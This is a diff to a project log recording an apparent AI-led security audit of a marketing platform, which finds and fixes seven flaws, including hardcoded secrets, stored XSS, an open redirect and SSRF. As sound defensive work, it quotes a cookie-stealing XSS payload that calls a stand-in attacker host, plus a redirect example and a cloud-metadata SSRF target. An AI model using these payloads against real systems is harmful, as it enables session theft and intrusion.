@@ -14664,3 +14664,247 @@ errors, typecheck and build clean.
 
 Every add-on sentence is derived from the table that bills. No API is sold. No SSO is
 sold. Nothing promises a service the platform has not got.
+
+---
+
+## 65. Seven ways in, found by reading the whole system and closed by driving each one (§194, 2026-12-12)
+
+**Owner: *"Do a very very very deep dive to the entire system and find every security issue that
+can make us vulnerable to any hacking or cyber attacks, then fix and close them."***
+
+A deep dive is not a dependency audit. `check:advisories` already fails the build on a CVE in a
+package, and §189 built the automated defect pipeline; neither reads our own code for the holes
+nobody has published an advisory about. So this read the parts of the system where untrusted input
+meets something consequential — request bodies, query strings, the two rules files, every
+destination the platform fetches, every credential comparison, every `dangerouslySetInnerHTML`
+site, every `exec(`, every literal that could be a key — and then **executed each finding**, because
+this repository's own history is that reading finds defects and only driving proves them closed.
+
+**Seven defects, every one fixed. Severity in the order they would have been exploited.**
+
+### F1 — CRITICAL: three hardcoded fallback secrets in a public repository
+
+| Module | The literal | What it protected |
+|---|---|---|
+| `backend/connections.ts` | `\|\| "mw-dev-connections-secret"` | The **AES-256-GCM key for customer integration credentials at rest** — WhatsApp tokens, ad-platform OAuth tokens |
+| `backend/email-events.ts` | `\|\| "mw-dev-tracking-secret"` | The signer for **tracking, click and unsubscribe tokens** |
+| `backend/reply-routing.ts` | `\|\| "mw-dev-reply-secret"` | The signer for **VERP bounce addresses** |
+
+Each read its variable and fell back to a string printed in the source of a public repository. With
+the variable unset — **which is the default, and `CRON_SECRET` being unset is already recorded in
+`STATE.md` as the reason sixteen scheduled routes are dark** — the key was not a secret at all.
+Anyone who could read the repository could mint a tracking token for any brand and any address
+(forge opens and clicks, poison the deliverability figures a customer makes decisions on,
+unsubscribe anybody from anybody), and forge a VERP bounce — which since §191 **suppresses an
+address across every tenant**, so one forged bounce could blacklist a rival's best customer
+platform-wide. The connections key is worse in kind: it is the key under which other people's
+OAuth tokens sit in our database.
+
+**`backend/secret-source.ts` is the single answer, and it refuses rather than improvises.**
+`secretFor(name)` reads the variable, accepts it only at **16 characters or more** (an operator who
+sets `SECRET=changeme` has configured nothing, and accepting it reproduces the defect with an extra
+step), and then branches on `NODE_ENV === "production"` — the same test `isolationUnavailable()`
+uses, deliberately, because a demo deployment with no configuration must keep working and a
+production deployment must refuse:
+
+- **production, no key → refused**, with a sentence naming the variable, what it protects, what is
+  consequently unavailable, and `openssl rand -hex 32`.
+- **development, no key → a random key per process**, minted once per name. It is not a fallback in
+  the old sense: nothing derived from it survives a restart, so it cannot quietly become the thing
+  production depends on, and it is not a value anybody can look up — the test asserts the generated
+  key appears in no file in the tree.
+
+**The refusal had to go into the primitive as well**, because `createHmac("sha256", "")` signs
+perfectly happily — an empty key is a valid HMAC key. So `opaque-token.ts` exports
+`MIN_SECRET_LENGTH`, `sealToken` returns `""` and `openToken` returns `null` when the secret is
+absent or short. And `verifyToken`'s **legacy** HMAC path (kept since §—, because mail already
+delivered carries the old format and one of those links is an unsubscribe) builds its own
+comparison and bypasses `openToken` entirely, so it gained its own `if (!SECRET()) return null`.
+`CRON_SECRET` is **no longer accepted as a stand-in** for the tracking key either: one secret doing
+two jobs means rotating the scheduler credential silently invalidates every tracking link already
+sitting in somebody's inbox.
+
+`connections.ts` now has `encKey(): Buffer | null` and an exported `encryptionUnavailable()`;
+`encrypt`/`decrypt` throw rather than use a published key. `getCredentials` already try/caught per
+field, so a connection stored under the old key degrades to metadata rather than crashing a screen.
+
+**Operator consequence, stated plainly rather than buried:** setting `EMAIL_TRACKING_SECRET`
+invalidates any token signed with the old literal. That is the point — those tokens were forgeable.
+
+### F2 — HIGH: stored XSS through the ad-canvas SVG, proven in a browser
+
+`resolveDoc` in `src/app/api/ad-canvas/route.ts` accepted `body.doc` on one condition — that
+`layers` was an array — and then returned `{ ...(posted as AdDoc), brandId }`. **Every other field
+of every layer was whatever the client sent**, and `renderSvg` emitted
+`font-weight="${l.weight}"` unescaped. A posted weight of
+
+```
+700" onload="fetch('https://evil.example/?c='+document.cookie)
+```
+
+closed the attribute and opened an event handler, in a document that is injected into the dashboard
+with `dangerouslySetInnerHTML` (`AdCanvas.tsx:156,294`) **and** served as `image/svg+xml` from our
+own origin (`route.ts:60`) — where it is a document, not an image, so script in it runs with our
+cookies. The document is saved, so the payload is stored and fires for anyone who opens that ad,
+including staff.
+
+**Three guards, each independent, because any one of them can be defeated by a change nobody
+reviews:**
+
+1. **The posted document is read, not cast.** `docFromUntrusted(input, brandId)` clamps weights to
+   the six the renderer supports, anchors/roles/alignments/fits to their unions, colours through
+   `parseHex`, fractions to ±4, strings capped with control characters stripped, at most 40 layers,
+   and **drops an unknown `kind` rather than guessing**.
+2. **The renderer escapes its own attributes** — `esc(String(l.weight))`, `esc(anchorAttr)`,
+   `esc(preserve)` — because `renderSvg` is exported and called from several places, and a builder
+   that hands a string to a browser must not depend on its caller having checked.
+3. **The response cannot execute.** `SVG_RESPONSE_HEADERS` serves it under
+   `default-src 'none'; img-src data: https:; style-src 'unsafe-inline'; sandbox` plus `nosniff`.
+   The site-wide CSP does not apply to a response that sets its own headers, so this one is the
+   guard that holds when the other two fail.
+
+**Two defects the double cast had been hiding** surfaced the moment it was written out properly:
+`origin` — a *required* field documented "where the artwork came from — never guessed" — was
+absent from the validated document, and `headline`, which `AdDoc` does not have, was being set.
+`} as AdDoc` had silenced both.
+
+**Driven in Chromium (`npm run drive:xss`), five configurations:** validated+escaped via innerHTML,
+escaped-only via innerHTML, and served with our headers — **all three silent, no handler in the DOM
+and no request to the attacker's host**; and two controls with every guard removed — **both fire**,
+`text@onload` present. A control that does not fire would mean the script proves nothing, so the
+driver fails if it stays silent.
+
+### F3 — HIGH: an open redirect on our own sending domain
+
+`/api/track/click` validated that `?u=` was http(s) and redirected to it — **and redirected even
+when the token was absent or forged**, with a comment explaining that this was deliberate "so the
+link works". The token authenticated the *recipient* and said nothing about the *destination*, which
+arrived in a separate parameter nothing covered. So
+`https://<our sending domain>/api/track/click?u=https://evil.example/login` was a redirect through
+the domain whose reputation the entire sending stack exists to build — the primitive a phishing page
+wants. It is also a deliverability problem in its own right: filters treat an open redirector on a
+sending domain as a phishing indicator, for every customer at once.
+
+**The destination is now signed into the link.** `signClickTarget(token, url)` is an HMAC over
+`click\0token\0url` (NUL-separated so no pair of values can collide), carried as `&s=`, and the
+route requires **all three**: an http(s) target, a token that verifies, and a signature covering
+that exact pair. A signature lifted from a real link does not transfer to another URL or another
+recipient. Anything else is refused with 400 and no `Location` header at all — a link we cannot
+prove we sent is not a link we forward a person along.
+
+### F4 — HIGH: SSRF in the deep crawler, which had the gate and never called it
+
+`crawler.ts` refuses private addresses before opening a socket, resolves the hostname and re-checks
+**every redirect hop by hand** — the manual chain exists precisely because `redirect: "follow"`
+hands the whole thing to a runtime that asks nothing. `deep-crawl.ts`, in the same module tree,
+reached far more URLs — `${origin}/robots.txt` for any origin at all, `${origin}/sitemap.xml`, every
+discovered link, the entry stylesheet — **with no destination check whatsoever and
+`redirect: "follow"`**. A public page answering `302 → http://169.254.169.254/latest/meta-data/` was
+fetched by the runtime and its body returned to the caller as page text: not blind SSRF, the
+response comes out. The guard was one import away and nobody had wired it.
+
+`fetchRefusal(url)` is now exported from `crawler.ts` — URL rules **and** post-resolution address
+rules in one call, since either alone is bypassable (a literal passes the name checks; a name
+resolving to `169.254.169.254` passes the literal checks) — and `fetchPage` uses it too, so there is
+one rulebook rather than one per reader. The deep crawler's fetcher walks redirects manually and
+calls the gate on every hop.
+
+**And a refusal is now a distinguishable fact.** `get()` returns `refused` with the reason rather
+than folding into `null`, because "we would not go there" and "it did not answer" are different
+things to tell a customer about their own site — and because a test could not tell them apart
+either: this container cannot route to `169.254.169.254` at all, so a test asserting only
+`ok === false` would have passed with the guard deleted. The crawl report now carries the refusal
+sentence, and the test asserts on it.
+
+### F5 — MEDIUM, latent: a rule whose comment promised a check it did not make
+
+```
+// businesses: owner full access; agency admins of the same agency may read.
+allow read: if request.auth != null
+  && (resource.data.ownerId == request.auth.uid
+      || request.auth.token.role == 'agency_admin');
+```
+
+"Of the same agency" was in the comment and **not in the rule**. One claim, any agency, **every
+business document on the platform** — every competitor's revenue, diagnostics and contact records,
+through a direct client connection with the API not in the path. Latent only because
+`setCustomUserClaims` appears nowhere in `src/`, so the claim is never issued; that is exactly the
+latency that ends when somebody wires up agency sign-in and trusts the comment.
+
+The link must now be **on the document and in the claim**, through `get(key, default)` on both sides
+because an absent field or claim raises an error in rules evaluation rather than reading as null,
+with defaults chosen so two absences can never compare equal.
+
+**Verified against Google's own rules engine** — and the line in `STATE.md` saying the rules were
+"NOT EMULATOR-VERIFIED (no firebase CLI here)" stopped being true: `npm i firebase-tools` in a
+scratch directory starts a real Firestore emulator in this container. `tests/security-rules.test.mjs`
+gained a test driving the real file: an `agency_admin` of `agency-1` reads `biz-a`, is **refused**
+`biz-b` (another agency) and `biz-c` (no link at all), a claim with no `agencyId` is refused every
+document, and the owner's own access is untouched. **Reverting the rule makes it fail** — mutation
+checked, not assumed.
+
+### F6 — MEDIUM: the scheduler credential compared with `===`
+
+`cronAuthorised` compared both the Vercel bearer and the `x-cron-secret` header with `===`. String
+equality in V8 returns at the first differing byte, so the time it takes leaks how many leading
+characters were right — and the cron routes deliberately have no rate limit, because the scheduler
+calls them. Both comparisons now go through `timingSafeEqual`, with the length checked **first and
+separately** because it throws on unequal lengths, which would be a 500 where a 401 belongs.
+
+### F7 — LOW: three file pickers offering the one type the server must never host
+
+`/api/brand-assets` has always excluded SVG from `ALLOWED`, for the stated reason that raw SVG can
+carry `<script>` and the bucket is served publicly. **Three file pickers listed
+`image/svg+xml` in their `accept` attribute**, and so did the 415 message: *"Use PNG/JPG/WEBP/SVG/GIF
+or MP4/WEBM."* The one surface a person actually reads said to use the type the code refuses — a
+customer filing a bug, and a nudge towards the file type we most want nobody to send.
+
+### What was examined and found sound
+
+Saying what held matters as much as what did not, so the next audit does not re-derive it:
+**command injection** — every `exec(` in `src/` is a regex `.exec()`, nothing spawns a shell;
+**path traversal** — the only `readFileSync` of an env-supplied path is the Google credentials file;
+**the other `dangerouslySetInnerHTML` sites** — `FaqJsonLd`, `SiteJsonLd`, `hostedPageJsonLd` and
+`renderBody` all escape; **`/api/siteraid` and `/api/geo`** do enforce auth (I first misread
+`const _auth = await requireAuth(req)` as a discarded result and corrected it before reporting);
+**`storage.rules`** — deny-by-default, tenant-scoped; **the header set** — HSTS, nosniff,
+frame-ancestors none, COOP and Permissions-Policy all present. The known CSP gap
+(`script-src 'self' 'unsafe-inline'`, pending a nonce) is unchanged and still recorded.
+
+### Verified
+
+**13 new tests in `tests/security-deep-dive.test.mjs` + 1 in `tests/security-rules.test.mjs`.**
+**15 of 15 mutants killed** (`npm run mutate:security`), each mutant being the *actual* vulnerable
+text where one existed — so a survivor would mean the real hole could come back unnoticed. **One
+mutant is reported EQUIVALENT and excluded from the count rather than claimed as killed**: dropping
+the length pre-check in `constantTimeEqual` changes nothing observable, because the surrounding
+try/catch returns false for the throw it causes. The non-equivalent version — neither guard — is a
+separate mutant and is killed.
+
+**`npm run drive:xss`: 5 proven, 0 broken,** in a real browser, and registered in
+`verify:drivers` so it re-runs without anybody remembering it.
+
+**12 gates pass. 2,536 tests: 2,516 pass, 8 skip loudly, 12 fail — the same 12 DNS failures as
+before this change, confirmed by running the suite in a clean worktree of the previous commit.**
+
+**Three of my own instruments were wrong, all three in the direction of reporting success:**
+the first XSS assertion searched for the substring `onload=` and failed on a *correctly escaped*
+document (what makes a handler a handler is the real quote that ends the attribute before it, so
+that is what is asserted on now); `assert.equal(res.status, 200, \`...${await res.text()}\`)`
+evaluates its message eagerly and consumed the body before the parse; and the env-catalogue scanner
+read **a comment explaining the F1 defect** as a variable named `X` that nobody had catalogued —
+prose read as code, for the third time in this repository's own instruments, now stripped with the
+non-vacuity guard (`found.size > 100`) keeping the strip honest. Two existing source-shape
+assertions also broke on behaviour-preserving changes and were rebound: one asserted the literal
+`return { ...(posted as AdDoc), brandId }` as its tenant-isolation proof — the same line that was
+the XSS hole — and one named the two per-hop guard calls that now live inside `fetchRefusal`.
+
+### Still open
+
+- **The CSP nonce** for `script-src` (deferred, recorded, unchanged by this work).
+- **`storage.rules` is still static-only** — the storage emulator was not started here.
+- **The authorised Firestore paths** of the new rule cannot be driven without credentials; what IS
+  driven is the rule itself, against the real engine.
+- **Owner action:** `EMAIL_TRACKING_SECRET` and `CONNECTIONS_SECRET` to 32+ random characters, in
+  the admin control centre or the hosting dashboard. Until then, in production, tracking tokens are
+  not minted and a connection cannot be saved — a refusal, by design, rather than a published key.
